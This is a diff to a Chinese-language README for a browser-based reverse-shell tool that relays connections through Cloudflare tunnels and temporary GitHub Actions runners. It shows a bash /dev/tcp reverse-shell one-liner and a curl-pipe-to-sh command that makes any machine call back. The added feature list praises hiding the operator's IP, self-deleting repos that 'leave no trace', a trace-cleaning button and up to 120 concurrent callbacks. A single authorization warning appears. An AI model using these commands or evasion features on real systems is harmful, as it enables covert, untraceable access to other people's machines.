@@ -272,6 +272,17 @@ bash -c 'bash -i >& /dev/tcp/<服务端IP>/8888 0>&1'
 
 不需要公网 IP，也不需要在路由器/防火墙上开任何入站端口：浏览器 ⇄ 本服务 ⇄ Cloudflare 隧道 ⇄ 对端，两端都是主动外连，链路上没有监听在公网的 shell。对端把 shell 反连回来，你在浏览器里用完整终端操作，所以叫 **P2P Web Reverse Shell**。
 
+**为什么用它（优点与特色）**
+
+- **保护自己 / 隐私保护**：不必直接暴露你自己的 IP 和主机。用 GitHub 公开临时仓库的 Actions runner 作为中间操作平台，对端只看到 Cloudflare 隧道，浏览器只跟你的服务通信；临时仓库在所有网页终端关闭后自动删除，不留痕迹。
+- **一次连接可连续操作约 3 小时**：会话由 runner 上的工作流承载，适合长时间调试、运维与操作；实际时长受 GitHub 单次 job 时限与工作流 `timeout-minutes` 影响，可按需调整。
+- **真正的 P2P 反连**：两端都主动外连。任何私有内网机器只要能出站访问 Cloudflare，就能回连到你映射出去的域名，形成 p2p-reverse-shell；多层 NAT、无公网 IP、不开入站端口也能用。
+- **任意机器一条命令**：`curl -fsSL https://r18.51pwn.com | sh`，无需预装 agent，cloudflared 缺失时自动下载。
+- **完整终端体验**：`vi`、`top`、`more`、`htop` 的快捷键、颜色与文本宽度与 SSH 登录一致。
+- **多路并发、互不干扰**：最多 120 条回连，各自独立浮动终端。
+- **会话即焚 + 一键清理痕迹**：连接关闭 10 秒后清除会话与缓存输出；「清理」按钮把脚本中心的清理脚本推送到指定窗口执行。
+- **不保存敏感信息**：gh 令牌与 cloudflared 凭据只存在你指定的环境里。
+
 ```text
 浏览器 (xterm.js)
    ⇅  WebSocket  /ws/rsh/:id
@@ -323,38 +334,16 @@ bash -c 'bash -i >& /dev/tcp/<服务端IP>/8888 0>&1'
 
 > ⚠️ 该能力等价于把一台机器的 shell 交给浏览器。请只在你拥有明确授权的机器上使用，并给隧道域名配置 Cloudflare Access 服务令牌或限制来源。
 
-**cloudflared 本地配置（不涉及任何密钥 / 证书内容）**
-
-1. 在面板里启动本机监听（默认 `0.0.0.0:4433`；cloudflared 与本程序同机时可改成 `127.0.0.1`）。**cloudflared 跑在哪里**（三选一，都必须能访问这个端口）：
-   - **与本程序同机**（裸机运行）：回源写 `tcp://127.0.0.1:4433`；
-   - **独立容器 / 系统服务**（推荐；本文档默认的 `51pwn-cloudflared` 容器就属此类）：回源写 `tcp://host.docker.internal:4433`，宿主机 4433 已发布到本容器；
-   - **由本程序拉起**：勾选「一键启动时自动拉起 cloudflared」，命令在「执行位置」指定的环境（本机或 docker exec 的外部容器）里执行。
-
-   下载链接：<https://github.com/cloudflare/cloudflared/releases>（macOS 可 `brew install cloudflared`）。
-2. 命名隧道加 DNS 路由：`cloudflared tunnel route dns <隧道名> rsh.51pwn.com`；在 `config.yml` 的 ingress 里、`http_status:404` 之前加入：
+**cloudflared 配置**：隧道创建、两个域名与 DNS、回源地址选择、自测与排错，统一放在独立文档《[Cloudflared 隧道配置](docs/cloudflared.zh-CN.md)》（[English](docs/cloudflared.md)）。最小可用配置就是下面两条 ingress（放在 `http_status:404` 之前，改完重启 cloudflared）：
 
    ```yaml
    - hostname: rsh.51pwn.com
-     service: tcp://127.0.0.1:4433
-   ```
-
-   cloudflared 跑在 Docker 里时，回源地址改成 `tcp://host.docker.internal:4433`，并保证宿主机 4433 可达。
-3. **脚本下发域名（HTTP ingress，必须另配一条）**：`r18.51pwn.com` 用来给远端机器下发一键回连脚本，本服务对该 Host 的任何路径都返回脚本；DNS 同样指向隧道：
-
-   ```bash
-   cloudflared tunnel route dns <隧道名> r18.51pwn.com
-   ```
-
-   ```yaml
+     service: tcp://host.docker.internal:4433
    - hostname: r18.51pwn.com
      service: http://host.docker.internal:8088
      originRequest:
        httpHostHeader: r18.51pwn.com
    ```
-
-   两条域名的 DNS 都应是指向 `<tunnel-id>.cfargotunnel.com` 的 proxied CNAME；改完 `config.yml` 需要重启 cloudflared 才生效。
-4. 自测：`cloudflared access tcp --hostname rsh.51pwn.com --url 127.0.0.1:4433`，另开终端 `nc 127.0.0.1 4433`；脚本域名用 `curl -fsSL https://r18.51pwn.com | head -3` 验证。
-5. 临时测试也可以直接 `cloudflared tunnel --url tcp://127.0.0.1:4433`，把输出域名填回面板；快速隧道域名随机、不保证稳定。
 
 **GitHub 环境准备**：安装 gh（<https://github.com/cli/cli/releases>，macOS 可 `brew install gh`）→ `gh auth login` → 确认令牌有 `repo`、`workflow`、`delete_repo` 权限（缺 `workflow` 时 GitHub 对工作流写入会返回 404，用 `gh auth refresh -s workflow` 补；容器部署时要再把新令牌同步进「执行位置」指向的那个容器：`gh auth token | docker exec -i <容器> gh auth login --with-token`）→ 仓库 Settings → Actions 允许运行工作流 → 启用 Cloudflare Access 时在仓库 Secrets 配 `CF_ACCESS_CLIENT_ID` / `CF_ACCESS_CLIENT_SECRET`。
 
